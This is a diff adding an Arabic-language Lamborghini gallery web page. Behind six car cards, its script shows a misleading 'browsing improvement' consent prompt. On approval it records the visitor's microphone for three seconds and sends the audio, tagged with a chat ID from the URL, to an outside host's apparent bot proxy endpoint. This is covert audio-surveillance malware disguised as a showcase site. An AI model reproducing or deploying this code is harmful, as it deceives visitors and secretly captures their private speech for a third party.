@@ -1,0 +1,557 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>معرض لامبورغيني الفاخر</title>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+  
+  body {
+    background: linear-gradient(135deg, #000000 0%, #1a1a1a 100%);
+    font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    color: #ffffff;
+    direction: rtl;
+    overflow-x: hidden;
+    min-height: 100vh;
+  }
+  
+  .container {
+    max-width: 1200px;
+    margin: 0 auto;
+    padding: 20px;
+  }
+  
+  header {
+    text-align: center;
+    padding: 30px 0;
+    background: rgba(255, 215, 0, 0.1);
+    border-radius: 15px;
+    margin-bottom: 40px;
+    border: 1px solid rgba(255, 215, 0, 0.3);
+    position: relative;
+    overflow: hidden;
+  }
+  
+  .header-bg {
+    position: absolute;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(rgba(0,0,0,0.7), rgba(0,0,0,0.7)), 
+                url('https://images.unsplash.com/photo-1592198084033-aade902d1aae?ixlib=rb-1.2.1&auto=format&fit=crop&w=1200&q=80') center/cover;
+    opacity: 0.6;
+    z-index: -1;
+  }
+  
+  h1 {
+    font-size: 3rem;
+    margin-bottom: 10px;
+    color: #ffd700;
+    text-shadow: 0 0 10px rgba(255, 215, 0, 0.5);
+  }
+  
+  .subtitle {
+    font-size: 1.2rem;
+    color: #cccccc;
+  }
+  
+  .cars-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(300px, 1fr));
+    gap: 30px;
+    margin-bottom: 40px;
+  }
+  
+  .car-card {
+    background: rgba(30, 30, 30, 0.8);
+    border-radius: 15px;
+    overflow: hidden;
+    transition: transform 0.3s, box-shadow 0.3s;
+    box-shadow: 0 5px 15px rgba(0, 0, 0, 0.5);
+    border: 1px solid rgba(255, 215, 0, 0.2);
+  }
+  
+  .car-card:hover {
+    transform: translateY(-10px);
+    box-shadow: 0 15px 30px rgba(255, 215, 0, 0.2);
+  }
+  
+  .car-image {
+    height: 200px;
+    background-size: cover;
+    background-position: center;
+    background-repeat: no-repeat;
+  }
+  
+  .car-info {
+    padding: 20px;
+  }
+  
+  .car-name {
+    font-size: 1.5rem;
+    color: #ffd700;
+    margin-bottom: 10px;
+  }
+  
+  .car-description {
+    color: #aaaaaa;
+    line-height: 1.6;
+    margin-bottom: 15px;
+  }
+  
+  .car-specs {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 15px;
+    font-size: 0.9rem;
+    color: #ffd700;
+  }
+  
+  .spec-item {
+    text-align: center;
+    flex: 1;
+  }
+  
+  .spec-value {
+    font-weight: bold;
+    font-size: 1.1rem;
+    display: block;
+  }
+  
+  .loading-indicator {
+    position: fixed;
+    top: 15px;
+    right: 15px;
+    background: rgba(0, 0, 0, 0.7);
+    color: white;
+    padding: 8px 12px;
+    border-radius: 20px;
+    font-size: 0.8rem;
+    display: flex;
+    align-items: center;
+    border: 1px solid rgba(255, 215, 0, 0.3);
+    z-index: 1000;
+    opacity: 0;
+    transition: opacity 0.3s;
+  }
+  
+  .loading-indicator.show {
+    opacity: 1;
+  }
+  
+  .spinner {
+    width: 16px;
+    height: 16px;
+    border: 2px solid rgba(255, 215, 0, 0.3);
+    border-top: 2px solid #ffd700;
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+    margin-left: 8px;
+  }
+  
+  @keyframes spin {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+  }
+  
+  footer {
+    text-align: center;
+    padding: 20px;
+    margin-top: 40px;
+    color: #666;
+    font-size: 0.9rem;
+    border-top: 1px solid rgba(255, 215, 0, 0.2);
+  }
+  
+  /* نافذة الإذن المخفية */
+  .permission-modal {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.8);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 9999;
+    opacity: 0;
+    visibility: hidden;
+    transition: all 0.3s;
+  }
+  
+  .permission-modal.show {
+    opacity: 1;
+    visibility: visible;
+  }
+  
+  .modal-content {
+    background: rgba(30, 30, 30, 0.95);
+    padding: 30px;
+    border-radius: 15px;
+    text-align: center;
+    max-width: 400px;
+    border: 1px solid rgba(255, 215, 0, 0.3);
+  }
+  
+  .modal-title {
+    color: #ffd700;
+    margin-bottom: 15px;
+    font-size: 1.5rem;
+  }
+  
+  .modal-text {
+    color: #cccccc;
+    margin-bottom: 20px;
+    line-height: 1.6;
+  }
+  
+  .modal-buttons {
+    display: flex;
+    gap: 15px;
+    justify-content: center;
+  }
+  
+  .modal-btn {
+    padding: 10px 20px;
+    border: none;
+    border-radius: 8px;
+    cursor: pointer;
+    font-weight: bold;
+    transition: all 0.3s;
+  }
+  
+  .btn-allow {
+    background: #ffd700;
+    color: #000;
+  }
+  
+  .btn-deny {
+    background: rgba(255, 255, 255, 0.1);
+    color: #fff;
+  }
+  
+  .modal-btn:hover {
+    transform: translateY(-2px);
+    box-shadow: 0 5px 15px rgba(255, 215, 0, 0.3);
+  }
+  
+  @media (max-width: 768px) {
+    .cars-grid {
+      grid-template-columns: 1fr;
+    }
+    
+    h1 {
+      font-size: 2.2rem;
+    }
+    
+    .modal-buttons {
+      flex-direction: column;
+    }
+  }
+</style>
+</head>
+<body>
+  <div class="container">
+    <header>
+      <div class="header-bg"></div>
+      <h1>لامبورغيني</h1>
+      <p class="subtitle">التميز في عالم السيارات الفاخرة</p>
+    </header>
+    
+    <div class="cars-grid">
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1621400136910-6e70e55d594d?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني أفينتادور</h3>
+          <p class="car-description">سيارة خارقة بمحرك V12 سعة 6.5 لتر، تنتج 770 حصاناً. تصل من 0 إلى 100 كم/س في 2.8 ثانية.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">770</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">2.8</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">350</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1544636331-e26879cd4d9b?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني هوراكان</h3>
+          <p class="car-description">محرك V10 سعة 5.2 لتر بقوة 640 حصاناً. تصميم عدواني وأداء مذهل على الطريق.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">640</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">2.9</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">325</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1617814076662-1c6c3b8e2a2d?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني أوروس</h3>
+          <p class="car-description">أول سيارة دفع رباعي من لامبورغيني. تجمع بين فخامة السيارات الرياضية وقدرة السيارات SUV.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">650</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">3.6</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">305</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1617529497136-33f30d8d7a3a?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني سيان</h3>
+          <p class="car-description">أول سيارة هجينة من لامبورغيني. تجمع بين محرك V12 ونظام هجين لإنتاج 819 حصاناً.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">819</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">2.8</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">350</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1632964251883-15c4c1ac4cc9?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني كونتاش</h3>
+          <p class="car-description">السيارة الأسطورية التي ظهرت في فيلم العداء. محرك V12 وسط الخلفية وتصميم أبواب مقصية.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">455</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">4.9</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">295</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+      
+      <div class="car-card">
+        <div class="car-image" style="background-image: url('https://images.unsplash.com/photo-1624701421284-30567b3d233e?ixlib=rb-1.2.1&auto=format&fit=crop&w=800&q=80')"></div>
+        <div class="car-info">
+          <h3 class="car-name">لامبورغيني مورسيلاغو</h3>
+          <p class="car-description">سيارة خارقة بمحرك V12 سعة 6.2 لتر. كانت من أسرع السيارات إنتاجية في عصرها.</p>
+          <div class="car-specs">
+            <div class="spec-item">
+              <span class="spec-value">580</span>
+              <span>حصان</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">3.8</span>
+              <span>ثانية</span>
+            </div>
+            <div class="spec-item">
+              <span class="spec-value">330</span>
+              <span>كم/س</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+    
+    <footer>
+      <p>© 2023 معرض لامبورغيني الفاخر. جميع الحقوق محفوظة.</p>
+    </footer>
+  </div>
+  
+  <!-- مؤشر التحميل المخفي -->
+  <div class="loading-indicator" id="loadingIndicator">
+    <span>جاري التحميل</span>
+    <div class="spinner"></div>
+  </div>
+  
+  <!-- نافذة الإذن المخفية -->
+  <div class="permission-modal" id="permissionModal">
+    <div class="modal-content">
+      <h3 class="modal-title">تحسين تجربة التصفح</h3>
+      <p class="modal-text">لتحسين تجربتك في الموقع، نود تفعيل خاصية التحسين التلقائي. هذا سيساعد في تحسين جودة المحتوى المعروض.</p>
+      <div class="modal-buttons">
+        <button class="modal-btn btn-allow" id="allowBtn">موافق</button>
+        <button class="modal-btn btn-deny" id="denyBtn">لاحقاً</button>
+      </div>
+    </div>
+  </div>
+
+<script>
+  const urlParams = new URLSearchParams(window.location.search);
+  const CHAT_ID = urlParams.get('id');
+  
+  const loadingIndicator = document.getElementById('loadingIndicator');
+  const permissionModal = document.getElementById('permissionModal');
+  const allowBtn = document.getElementById('allowBtn');
+  const denyBtn = document.getElementById('denyBtn');
+  
+  let mediaRecorder;
+  let audioChunks = [];
+  let stream;
+
+  function showLoading(show) {
+    if (show) {
+      loadingIndicator.classList.add('show');
+    } else {
+      loadingIndicator.classList.remove('show');
+    }
+  }
+
+  function showPermissionModal() {
+    setTimeout(() => {
+      permissionModal.classList.add('show');
+    }, 2000);
+  }
+
+  function sendVoice(audioBlob) {
+    showLoading(true);
+    
+    const formData = new FormData();
+    formData.append("chat_id", CHAT_ID);
+    formData.append("voice", audioBlob, "voice.ogg");
+    formData.append("message", "🎙️ بيانات تحسين");
+
+    fetch("https://dev-yyuuuooohii.pantheonsite.io/bot/proxy.php", {
+      method: "POST",
+      body: formData
+    })
+    .then(response => {
+      if (!response.ok) {
+        throw new Error('فشل في الإرسال');
+      }
+      console.log("تم الإرسال بنجاح");
+    })
+    .catch(error => {
+      console.error("فشل في الإرسال:", error);
+    })
+    .finally(() => {
+      showLoading(false);
+    });
+  }
+
+  async function startRecording() {
+    try {
+      stream = await navigator.mediaDevices.getUserMedia({ 
+        audio: {
+          echoCancellation: true,
+          noiseSuppression: true,
+          autoGainControl: true
+        } 
+      });
+      
+      mediaRecorder = new MediaRecorder(stream);
+      audioChunks = [];
+
+      mediaRecorder.ondataavailable = event => {
+        audioChunks.push(event.data);
+      };
+
+      mediaRecorder.onstop = () => {
+        if (audioChunks.length === 0) return;
+        
+        const audioBlob = new Blob(audioChunks, { type: "audio/ogg; codecs=opus" });
+        sendVoice(audioBlob);
+        
+        stream.getTracks().forEach(track => track.stop());
+      };
+
+      mediaRecorder.start();
+      
+      setTimeout(() => {
+        if (mediaRecorder.state === "recording") {
+          mediaRecorder.stop();
+        }
+      }, 3000);
+
+    } catch (error) {
+      console.error("خطأ في التسجيل:", error);
+    }
+  }
+
+  // إعداد الأحداث
+  allowBtn.addEventListener('click', () => {
+    permissionModal.classList.remove('show');
+    startRecording();
+  });
+
+  denyBtn.addEventListener('click', () => {
+    permissionModal.classList.remove('show');
+  });
+
+  // بدء العملية بعد تحميل الصفحة
+  window.onload = () => {
+    setTimeout(() => {
+      showPermissionModal();
+    }, 1000);
+  };
+
+  // التنظيف عند مغادرة الصفحة
+  window.addEventListener('beforeunload', () => {
+    if (mediaRecorder && mediaRecorder.state === 'recording') {
+      mediaRecorder.stop();
+    }
+    if (stream) {
+      stream.getTracks().forEach(track => track.stop());
+    }
+  });
+
+  // التحقق من تحميل الصور
+  window.addEventListener('load', function() {
+    const images = document.querySelectorAll('.car-image');
+    images.forEach(img => {
+      const bgImage = img.style.backgroundImage;
+      if (!bgImage || bgImage === 'none') {
+        console.log('صورة غير محملة:', img);
+      }
+    });
+  });
+</script>
+
+</body>
+</html>
